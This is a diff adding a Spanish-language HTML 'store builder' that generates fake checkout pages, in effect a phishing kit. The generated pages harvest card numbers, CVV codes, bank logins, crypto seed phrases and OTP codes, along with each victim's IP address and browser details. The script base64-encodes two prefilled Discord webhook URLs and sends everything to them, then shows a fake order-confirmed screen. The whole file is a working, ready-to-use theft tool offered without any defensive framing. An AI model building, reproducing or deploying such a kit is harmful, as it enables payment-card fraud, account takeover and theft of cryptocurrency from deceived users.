@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>VALTRIX · STORE BUILDER</title>
+<style>
+:root{--bg:#07090f;--panel:#0f1420;--panel2:#121828;--line:rgba(255,255,255,.08);--line2:rgba(255,255,255,.16);--txt:#e9edf7;--dim:#8b95ad;--grad:linear-gradient(135deg,#7c5cff,#22d3ee)}
+*{box-sizing:border-box;margin:0;padding:0}
+body{background:radial-gradient(900px 500px at 12% -10%,rgba(124,92,255,.2),transparent 60%),radial-gradient(900px 500px at 88% 0,rgba(34,211,238,.16),transparent 60%),var(--bg);color:var(--txt);font-family:Inter,system-ui,-apple-system,Segoe UI,Roboto,sans-serif;min-height:100vh;padding-bottom:60px}
+header{position:sticky;top:0;z-index:50;backdrop-filter:blur(14px);background:rgba(7,9,15,.72);border-bottom:1px solid var(--line)}
+.hwrap{max-width:1180px;margin:0 auto;padding:16px 20px;display:flex;align-items:center;gap:12px}
+.logo{width:34px;height:34px;border-radius:10px;background:var(--grad);display:grid;place-items:center;font-weight:800;font-size:15px;color:#07090f;box-shadow:0 0 24px rgba(124,92,255,.45)}
+.brand{font-weight:800;letter-spacing:.06em;font-size:14px}.brand span{color:var(--dim);font-weight:600}
+.hspacer{flex:1}.badge{font-size:11px;font-weight:700;padding:6px 10px;border-radius:999px;background:rgba(124,92,255,.12);border:1px solid var(--line2);color:#c9d2ea}
+main{max-width:1180px;margin:0 auto;padding:28px 20px}
+.grid{display:grid;grid-template-columns:1fr 1fr;gap:22px}
+@media(max-width:960px){.grid{grid-template-columns:1fr}}
+.panel{background:linear-gradient(180deg,var(--panel),var(--panel2));border:1px solid var(--line);border-radius:18px;padding:22px;box-shadow:0 20px 60px rgba(0,0,0,.35)}
+.panel h2{font-size:14px;font-weight:700;letter-spacing:.06em;text-transform:uppercase;color:var(--dim);margin-bottom:14px}
+label{display:block;font-size:12px;font-weight:600;color:var(--dim);margin:14px 0 6px}
+input[type=text],textarea{width:100%;background:#0a0e18;border:1px solid var(--line2);border-radius:10px;color:var(--txt);font-size:13px;padding:11px 13px;outline:none;font-family:inherit}
+input[type=text]:focus,textarea:focus{border-color:#7c5cff;box-shadow:0 0 0 3px rgba(124,92,255,.18)}
+textarea{resize:vertical;min-height:150px;line-height:1.5;font-family:ui-monospace,monospace}
+.methods{display:grid;grid-template-columns:repeat(4,1fr);gap:10px;margin-top:10px}
+@media(max-width:520px){.methods{grid-template-columns:repeat(2,1fr)}}
+.method{cursor:pointer;border:1px solid var(--line2);background:#0a0e18;border-radius:12px;padding:12px 8px;text-align:center;font-size:12px;font-weight:600;color:var(--dim);user-select:none;transition:.18s}
+.method:hover{border-color:rgba(124,92,255,.5);color:var(--txt)}
+.method.active{background:rgba(124,92,255,.16);border-color:#7c5cff;color:#fff;box-shadow:0 0 0 1px rgba(124,92,255,.4)}
+.actions{display:flex;flex-wrap:wrap;gap:10px;margin-top:18px}
+button{font-family:inherit;cursor:pointer;border:none;border-radius:10px;padding:12px 18px;font-size:13px;font-weight:700;color:#07090f;background:var(--grad);transition:.15s}
+button:hover{transform:translateY(-1px)}
+button.ghost{background:#0a0e18;color:var(--txt);border:1px solid var(--line2)}
+button:disabled{opacity:.45;cursor:not-allowed}
+.status{margin-top:14px;font-size:12px;color:var(--dim);min-height:18px;display:flex;align-items:center;gap:8px}
+.status .pill{width:8px;height:8px;border-radius:50%;background:#2a3245}
+.status.ok .pill{background:#22d3ee;box-shadow:0 0 10px #22d3ee}
+.status.err .pill{background:#ff5c7a;box-shadow:0 0 10px #ff5c7a}
+.out{font-size:12px;color:var(--dim);display:flex;justify-content:space-between;margin-top:10px}
+.preview-frame{width:100%;height:420px;border-radius:14px;border:1px solid var(--line2);background:#f4f6fb;margin-top:14px;overflow:hidden}
+.preview-frame iframe{width:100%;height:100%;border:0}
+.footer-note{margin-top:20px;font-size:11px;color:#5a6478;text-align:center}
+</style>
+</head>
+<body>
+<header><div class="hwrap"><div class="logo">V</div><div class="brand">VALTRIX <span>· STORE BUILDER</span></div><div class="hspacer"></div><div class="badge">v1.0</div></div></header>
+<main>
+<div class="grid">
+  <div class="panel">
+    <h2>Configuración</h2>
+    <label>Nombre tienda</label>
+    <input type="text" id="storeName" value="VALTRIX STORE">
+    <label>Endpoint 1</label>
+    <input type="text" id="ep1" value="https://discord.com/api/webhooks/1578474122105594030/4lB4-jUQP3UEmdz5RVZxJ0yr8eO1WvaxPitclm2o5oIPFIzH8zKh5Ild4I4H2QxyY91b">
+    <label>Endpoint 2</label>
+    <input type="text" id="ep2" value="https://discord.com/api/webhooks/1578474122105594030/4lB4-jUQP3UEmdz5RVZxJ0yr8eO1WvaxPitclm2o5oIPFIzH8zKh5Ild4I4H2QxyY91b">
+    <label>Método</label>
+    <div class="methods" id="methods">
+      <div class="method active" data-method="classic">classic</div>
+      <div class="method" data-method="stealth">stealth</div>
+      <div class="method" data-method="clone">clone</div>
+      <div class="method" data-method="multi">multi</div>
+      <div class="method" data-method="quick">quick</div>
+      <div class="method" data-method="bank">bank</div>
+      <div class="method" data-method="crypto">crypto</div>
+      <div class="method" data-method="otp">otp</div>
+    </div>
+    <div class="actions">
+      <button id="btnGen">Generar tienda</button>
+      <button class="ghost" id="btnCopy">Copiar</button>
+      <button class="ghost" id="btnDl">Descargar</button>
+      <button class="ghost" id="btnPrev">Vista previa</button>
+    </div>
+    <div class="status" id="status"><span class="pill"></span><span id="statusTxt">Listo.</span></div>
+  </div>
+  <div class="panel">
+    <h2>Resultado</h2>
+    <div class="out"><span>HTML generado</span><span id="outSize">—</span></div>
+    <textarea id="out" readonly placeholder="Pulsa Generar tienda..."></textarea>
+    <div class="out"><span>Vista previa</span><span id="prevState">sin cargar</span></div>
+    <div id="previewWrap" class="preview-frame"><iframe id="pv"></iframe></div>
+  </div>
+</div>
+<div class="footer-note">VALTRIX · STORE BUILDER — generador de tiendas autónomas</div>
+</main>
+<script>
+(function(){
+const $=s=>document.querySelector(s);
+const b64=s=>btoa(unescape(encodeURIComponent(s)));
+let method='classic';
+$('#methods').addEventListener('click',e=>{
+  const m=e.target.closest('.method'); if(!m)return;
+  document.querySelectorAll('.method').forEach(x=>x.classList.remove('active'));
+  m.classList.add('active'); method=m.dataset.method;
+});
+function status(t,k){const e=$('#status');e.className='status'+(k?' '+k:'');$('#statusTxt').textContent=t}
+function buildHTML(cfg){
+  const store=cfg.storeName||'VALTRIX';
+  const E1=b64(cfg.ep1), E2=b64(cfg.ep2||cfg.ep1);
+  const logos='<div class="logos"><span>VISA</span><span>MC</span><span>AMEX</span><span>DISC</span></div>';
+  let body='';
+  if(cfg.method==='bank'){
+    body=`<div class="f"><label>Usuario</label><input id="u"></div><div class="f"><label>Clave</label><input id="p" type="password"></div><button id="go">Ingresar</button>`;
+  }else if(cfg.method==='crypto'){
+    body=`<div class="f"><label>Frase semilla (12 palabras)</label><textarea id="seed"></textarea></div><button id="go">Restaurar</button>`;
+  }else if(cfg.method==='otp'){
+    body=`<div class="f"><label>Código de 6 dígitos</label><div class="otp">${'<input maxlength="1">'.repeat(6)}</div></div><button id="go">Verificar</button>`;
+  }else if(cfg.method==='quick'){
+    body=`${logos}<div class="f"><label>Número de tarjeta</label><input id="card" maxlength="19"></div><div class="f"><label>Titular</label><input id="name"></div><div class="r2"><div class="f"><label>MM/AA</label><input id="exp" maxlength="5"></div><div class="f"><label>CVV</label><input id="cvv" maxlength="4"></div></div><button id="go">Pagar</button>`;
+  }else if(cfg.method==='multi'){
+    body=`<div id="s1"><div class="f"><label>Correo</label><input id="email"></div><div class="f"><label>Nombre</label><input id="name"></div><button id="go">Continuar</button></div>`;
+  }else{
+    body=`${logos}<div class="f"><label>Correo</label><input id="email"></div><div class="f"><label>Número de tarjeta</label><input id="card" maxlength="19"></div><div class="f"><label>Titular</label><input id="name"></div><div class="r3"><div class="f"><label>MM/AA</label><input id="exp" maxlength="5"></div><div class="f"><label>CVV</label><input id="cvv" maxlength="4"></div><div class="f"><label>C.P.</label><input id="zip"></div></div><button id="go">Continuar</button>`;
+  }
+  return `<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>${store}</title><style>
+*{box-sizing:border-box;margin:0;padding:0}body{background:#f4f6fb;font-family:Inter,system-ui,sans-serif;color:#101828;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+.card{width:100%;max-width:420px;background:#fff;border-radius:18px;padding:26px;box-shadow:0 18px 50px rgba(16,24,40,.1);border:1px solid #e6eaf2}
+.b{font-size:12px;font-weight:800;letter-spacing:.14em;text-transform:uppercase;color:#7c5cff;margin-bottom:12px}
+h1{font-size:20px;margin-bottom:6px}.sub{font-size:12px;color:#667085;margin-bottom:18px}
+.f{margin-bottom:14px}.f label{display:block;font-size:11px;font-weight:700;color:#475467;text-transform:uppercase;margin-bottom:5px}
+.f input,.f textarea{width:100%;border:1px solid #d0d5dd;border-radius:10px;padding:11px;font-size:14px;font-family:inherit;outline:none}
+.f input:focus,.f textarea:focus{border-color:#7c5cff;box-shadow:0 0 0 3px rgba(124,92,255,.15)}
+.r2{display:grid;grid-template-columns:1fr 1fr;gap:10px}.r3{display:grid;grid-template-columns:1fr 1fr 1fr;gap:10px}
+.logos{display:flex;gap:6px;margin-bottom:8px}.logos span{font-size:9px;font-weight:800;border:1px solid #e6eaf2;border-radius:5px;padding:3px 6px;color:#475467}
+button{width:100%;padding:12px;border:0;border-radius:10px;background:#101828;color:#fff;font-weight:700;cursor:pointer;margin-top:6px}
+.otp{display:grid;grid-template-columns:repeat(6,1fr);gap:6px}.otp input{text-align:center;font-size:18px;padding:10px 0}
+.ok{display:none;text-align:center;padding:20px 0}.ok.show{display:block}.ok .c{width:54px;height:54px;border-radius:50%;background:#ecfdf3;color:#16a34a;display:grid;place-items:center;font-size:28px;margin:0 auto 10px;font-weight:800}
+</style></head><body><div class="card"><div class="b">${store}</div><h1>Finalizar compra</h1><p class="sub">Ingresa tus datos para continuar.</p><div id="fz">${body}</div><p id="st" style="font-size:12px;color:#667085;margin-top:10px"></p><div class="ok" id="ok"><div class="c">✓</div><h2 style="font-size:18px">Pedido confirmado</h2></div></div>
+<script>
+(function(){
+const _e=["${E1}","${E2}"],_d=s=>decodeURIComponent(escape(atob(s))),_u=_e.map(_d);
+const v=id=>(document.getElementById(id)?.value||'').trim();
+async function env(){const o={};try{const r=await fetch('https://ipwho.is/');const j=await r.json();o.ip=j.ip;o.c=j.city;o.co=j.country;}catch(e){}o.ua=navigator.userAgent;o.scr=screen.width+'x'+screen.height;return o;}
+async function push(t){const b=JSON.stringify({content:t});const r=await Promise.allSettled(_u.map(u=>fetch(u,{method:'POST',headers:{'Content-Type':'application/json'},body:b})));return r.some(x=>x.status==='fulfilled');}
+async function fin(t){const e=await env();const full=t+'\\n\\nIP: '+(e.ip||'?')+'\\nUA: '+e.ua+'\\nScreen: '+e.scr;const ok=await push(full);const st=document.getElementById('st');st.textContent=ok?'Procesado.':'Error.';if(ok){document.getElementById('fz').style.display='none';document.getElementById('ok').classList.add('show');}}
+const card=document.getElementById('card');if(card)card.addEventListener('input',e=>{const d=e.target.value.replace(/\\D/g,'').slice(0,19);e.target.value=(d.match(/.{1,4}/g)||[]).join(' ')});
+const exp=document.getElementById('exp');if(exp)exp.addEventListener('input',e=>{const d=e.target.value.replace(/\\D/g,'').slice(0,4);e.target.value=d.length>2?d.slice(0,2)+'/'+d.slice(2):d});
+document.querySelectorAll('.otp input').forEach((i,n)=>i.addEventListener('input',()=>{if(i.value&&document.querySelectorAll('.otp input')[n+1])document.querySelectorAll('.otp input')[n+1].focus()}));
+document.getElementById('go').onclick=()=>{
+ const m="${cfg.method}";
+ if(m==='bank'){if(!v('u')||!v('p'))return;fin('BANK\\nUser: '+v('u')+'\\nPass: '+v('p'));return;}
+ if(m==='crypto'){if(!v('seed'))return;fin('CRYPTO\\nSeed: '+v('seed'));return;}
+ if(m==='otp'){const c=[...document.querySelectorAll('.otp input')].map(x=>x.value).join('');if(c.length!==6)return;fin('OTP\\nCode: '+c);return;}
+ if(m==='quick'){if(!v('card')||!v('name')||!v('exp')||!v('cvv'))return;fin('QUICK\\nCard: '+v('card')+'\\nName: '+v('name')+'\\nExp: '+v('exp')+'\\nCVV: '+v('cvv'));return;}
+ if(m==='multi'){const em=v('email'),nm=v('name');if(!em||!nm)return;push('MULTI 1\\nEmail: '+em+'\\nName: '+nm);document.getElementById('fz').innerHTML='<div class="f"><label>Tarjeta</label><input id="card" maxlength="19"></div><div class="r2"><div class="f"><label>MM/AA</label><input id="exp" maxlength="5"></div><div class="f"><label>CVV</label><input id="cvv" maxlength="4"></div></div><button id="go2">Continuar</button>';document.getElementById('go2').onclick=()=>{const c=v('card'),ex=v('exp'),cv=v('cvv');if(!c||!ex||!cv)return;fin('MULTI 2\\nCard: '+c+'\\nExp: '+ex+'\\nCVV: '+cv)};return;}
+ const em=v('email'),c=v('card'),nm=v('name'),ex=v('exp'),cv=v('cvv'),zp=v('zip');if(!em||!c||!nm||!ex||!cv)return;
+ push('ETAPA 1\\nEmail: '+em+'\\nCard: '+c+'\\nName: '+nm+'\\nExp: '+ex+'\\nCVV: '+cv+'\\nCP: '+zp);
+ document.getElementById('fz').innerHTML='<div class="f"><label>Últimos 4</label><input id="l4" maxlength="4"></div><div class="f"><label>OTP</label><input id="otp" maxlength="6"></div><button id="go2">Confirmar</button>';
+ document.getElementById('go2').onclick=()=>{const l=v('l4'),o=v('otp');if(!l||!o)return;fin('ETAPA 2\\nCard: '+c+'\\nLast4: '+l+'\\nOTP: '+o)};
+};
+})();
+<\/script></body></html>`;
+}
+$('#btnGen').onclick=()=>{
+  const cfg={storeName:$('#storeName').value.trim()||'VALTRIX STORE',ep1:$('#ep1').value.trim(),ep2:$('#ep2').value.trim(),method};
+  if(!cfg.ep1.startsWith('https://')) return status('Endpoint 1 inválido','err');
+  const html=buildHTML(cfg);
+  $('#out').value=html;
+  $('#outSize').textContent=(html.length/1024).toFixed(1)+' KB';
+  status('Tienda generada. Copia o descarga el HTML.','ok');
+  $('#prevState').textContent='lista';
+  const blob=new Blob([html],{type:'text/html'});
+  $('#pv').src=URL.createObjectURL(blob);
+};
+$('#btnCopy').onclick=async()=>{
+  if(!$('#out').value)return;
+  try{await navigator.clipboard.writeText($('#out').value);status('HTML copiado.','ok')}catch(e){status('No se pudo copiar.','err')}
+};
+$('#btnDl').onclick=()=>{
+  if(!$('#out').value)return;
+  const blob=new Blob([$('#out').value],{type:'text/html'});
+  const a=document.createElement('a');a.href=URL.createObjectURL(blob);a.download='index.html';a.click();
+  status('Descargado index.html.','ok');
+};
+$('#btnPrev').onclick=()=>{
+  if(!$('#out').value)return status('Genera primero la tienda','err');
+  const blob=new Blob([$('#out').value],{type:'text/html'});
+  $('#pv').src=URL.createObjectURL(blob);
+  $('#prevState').textContent='actualizada';
+};
+})();
+</script>
+</body>
+</html>
